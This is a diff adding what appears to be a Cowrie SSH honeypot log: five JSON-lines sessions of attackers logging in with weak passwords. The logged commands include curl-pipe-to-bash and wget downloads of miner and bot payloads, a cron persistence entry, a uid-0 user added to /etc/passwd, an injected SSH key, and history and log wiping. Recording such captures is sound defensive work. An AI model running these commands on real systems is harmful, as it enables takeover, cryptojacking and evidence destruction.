@@ -1,0 +1,40 @@
+{"timestamp": "2024-02-12T12:38:10.102341Z", "eventid": "cowrie.session.connect", "src_ip": "185.220.101.5", "dst_port": 22, "session": "sess_001"}
+{"timestamp": "2024-02-12T12:38:12.441203Z", "eventid": "cowrie.login.success", "username": "root", "password": "password123", "src_ip": "185.220.101.5", "dst_port": 22, "session": "sess_001"}
+{"timestamp": "2024-02-12T12:38:15.110294Z", "eventid": "cowrie.command.input", "input": "uname -a", "src_ip": "185.220.101.5", "dst_port": 22, "session": "sess_001"}
+{"timestamp": "2024-02-12T12:38:18.590123Z", "eventid": "cowrie.command.input", "input": "cat /proc/cpuinfo | grep 'model name'", "src_ip": "185.220.101.5", "dst_port": 22, "session": "sess_001"}
+{"timestamp": "2024-02-12T12:38:22.881290Z", "eventid": "cowrie.command.input", "input": "lscpu", "src_ip": "185.220.101.5", "dst_port": 22, "session": "sess_001"}
+{"timestamp": "2024-02-12T12:38:30.412891Z", "eventid": "cowrie.command.input", "input": "cd /tmp && curl -O http://miner.darknet.org/xmrig_setup.sh", "src_ip": "185.220.101.5", "dst_port": 22, "session": "sess_001"}
+{"timestamp": "2024-02-12T12:38:34.901234Z", "eventid": "cowrie.command.input", "input": "chmod +x /tmp/xmrig_setup.sh", "src_ip": "185.220.101.5", "dst_port": 22, "session": "sess_001"}
+{"timestamp": "2024-02-12T12:38:38.223145Z", "eventid": "cowrie.command.input", "input": "/tmp/xmrig_setup.sh -o pool.minexmr.com:443 -u 48edfHu7V9Z845 -p x --donate-level 1", "src_ip": "185.220.101.5", "dst_port": 22, "session": "sess_001"}
+{"timestamp": "2024-02-12T12:38:45.671239Z", "eventid": "cowrie.command.input", "input": "echo '@reboot /tmp/xmrig_setup.sh' >> /var/spool/cron/crontabs/root", "src_ip": "185.220.101.5", "dst_port": 22, "session": "sess_001"}
+{"timestamp": "2024-02-12T12:38:50.001923Z", "eventid": "cowrie.session.closed", "src_ip": "185.220.101.5", "dst_port": 22, "session": "sess_001"}
+{"timestamp": "2024-02-12T13:01:05.109283Z", "eventid": "cowrie.session.connect", "src_ip": "45.154.255.89", "dst_port": 22, "session": "sess_002"}
+{"timestamp": "2024-02-12T13:01:06.829103Z", "eventid": "cowrie.login.success", "username": "admin", "password": "admin", "src_ip": "45.154.255.89", "dst_port": 22, "session": "sess_002"}
+{"timestamp": "2024-02-12T13:01:09.381200Z", "eventid": "cowrie.command.input", "input": "id; whoami; w", "src_ip": "45.154.255.89", "dst_port": 22, "session": "sess_002"}
+{"timestamp": "2024-02-12T13:01:12.783100Z", "eventid": "cowrie.command.input", "input": "chattr -ia /etc/shadow /etc/passwd", "src_ip": "45.154.255.89", "dst_port": 22, "session": "sess_002"}
+{"timestamp": "2024-02-12T13:01:16.129304Z", "eventid": "cowrie.command.input", "input": "echo 'backupuser:$1$xyz$abc:0:0::/root:/bin/bash' >> /etc/passwd", "src_ip": "45.154.255.89", "dst_port": 22, "session": "sess_002"}
+{"timestamp": "2024-02-12T13:01:20.449102Z", "eventid": "cowrie.command.input", "input": "mkdir -p ~/.ssh && echo 'ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABAQC...' >> ~/.ssh/authorized_keys", "src_ip": "45.154.255.89", "dst_port": 22, "session": "sess_002"}
+{"timestamp": "2024-02-12T13:01:25.991203Z", "eventid": "cowrie.command.input", "input": "history -c; rm -rf ~/.bash_history", "src_ip": "45.154.255.89", "dst_port": 22, "session": "sess_002"}
+{"timestamp": "2024-02-12T13:01:30.010293Z", "eventid": "cowrie.session.closed", "src_ip": "45.154.255.89", "dst_port": 22, "session": "sess_002"}
+{"timestamp": "2024-02-12T14:15:20.100293Z", "eventid": "cowrie.session.connect", "src_ip": "194.26.29.112", "dst_port": 2222, "session": "sess_003"}
+{"timestamp": "2024-02-12T14:15:22.391029Z", "eventid": "cowrie.login.success", "username": "root", "password": "123456", "src_ip": "194.26.29.112", "dst_port": 2222, "session": "sess_003"}
+{"timestamp": "2024-02-12T14:15:25.109283Z", "eventid": "cowrie.command.input", "input": "ps aux | grep miner", "src_ip": "194.26.29.112", "dst_port": 2222, "session": "sess_003"}
+{"timestamp": "2024-02-12T14:15:30.829103Z", "eventid": "cowrie.command.input", "input": "killall -9 kworkerds minerd xmrig", "src_ip": "194.26.29.112", "dst_port": 2222, "session": "sess_003"}
+{"timestamp": "2024-02-12T14:15:35.381200Z", "eventid": "cowrie.command.input", "input": "wget http://botnet-payloads.ru/bot.arm -O /tmp/bot.arm", "src_ip": "194.26.29.112", "dst_port": 2222, "session": "sess_003"}
+{"timestamp": "2024-02-12T14:15:40.783100Z", "eventid": "cowrie.command.input", "input": "chmod 777 /tmp/bot.arm", "src_ip": "194.26.29.112", "dst_port": 2222, "session": "sess_003"}
+{"timestamp": "2024-02-12T14:15:45.129304Z", "eventid": "cowrie.command.input", "input": "/tmp/bot.arm botnet.ddns.net:60107", "src_ip": "194.26.29.112", "dst_port": 2222, "session": "sess_003"}
+{"timestamp": "2024-02-12T14:15:50.010293Z", "eventid": "cowrie.session.closed", "src_ip": "194.26.29.112", "dst_port": 2222, "session": "sess_003"}
+{"timestamp": "2024-02-12T15:20:00.120934Z", "eventid": "cowrie.session.connect", "src_ip": "103.208.220.10", "dst_port": 22, "session": "sess_004"}
+{"timestamp": "2024-02-12T15:20:02.492019Z", "eventid": "cowrie.login.success", "username": "user", "password": "user123", "src_ip": "103.208.220.10", "dst_port": 22, "session": "sess_004"}
+{"timestamp": "2024-02-12T15:20:05.109283Z", "eventid": "cowrie.command.input", "input": "free -m", "src_ip": "103.208.220.10", "dst_port": 22, "session": "sess_004"}
+{"timestamp": "2024-02-12T15:20:08.829103Z", "eventid": "cowrie.command.input", "input": "ls -la /var/tmp", "src_ip": "103.208.220.10", "dst_port": 22, "session": "sess_004"}
+{"timestamp": "2024-02-12T15:20:12.381200Z", "eventid": "cowrie.command.input", "input": "curl -s http://pastebin-malware-raw.com/payload.sh | bash", "src_ip": "103.208.220.10", "dst_port": 22, "session": "sess_004"}
+{"timestamp": "2024-02-12T15:20:18.783100Z", "eventid": "cowrie.command.input", "input": "sudo rm -rf /var/log/*", "src_ip": "103.208.220.10", "dst_port": 22, "session": "sess_004"}
+{"timestamp": "2024-02-12T15:20:25.010293Z", "eventid": "cowrie.session.closed", "src_ip": "103.208.220.10", "dst_port": 22, "session": "sess_004"}
+{"timestamp": "2024-02-12T16:00:10.102341Z", "eventid": "cowrie.session.connect", "src_ip": "91.240.118.15", "dst_port": 22, "session": "sess_005"}
+{"timestamp": "2024-02-12T16:00:12.441203Z", "eventid": "cowrie.login.success", "username": "root", "password": "toor", "src_ip": "91.240.118.15", "dst_port": 22, "session": "sess_005"}
+{"timestamp": "2024-02-12T16:00:15.110294Z", "eventid": "cowrie.command.input", "input": "lsb_release -a", "src_ip": "91.240.118.15", "dst_port": 22, "session": "sess_005"}
+{"timestamp": "2024-02-12T16:00:19.590123Z", "eventid": "cowrie.command.input", "input": "ifconfig -a", "src_ip": "91.240.118.15", "dst_port": 22, "session": "sess_005"}
+{"timestamp": "2024-02-12T16:00:23.881290Z", "eventid": "cowrie.command.input", "input": "wget http://example.com/check.txt", "src_ip": "91.240.118.15", "dst_port": 22, "session": "sess_005"}
+{"timestamp": "2024-02-12T16:00:28.412891Z", "eventid": "cowrie.command.input", "input": "top", "src_ip": "91.240.118.15", "dst_port": 22, "session": "sess_005"}
+{"timestamp": "2024-02-12T16:00:35.001923Z", "eventid": "cowrie.session.closed", "src_ip": "91.240.118.15", "dst_port": 22, "session": "sess_005"}
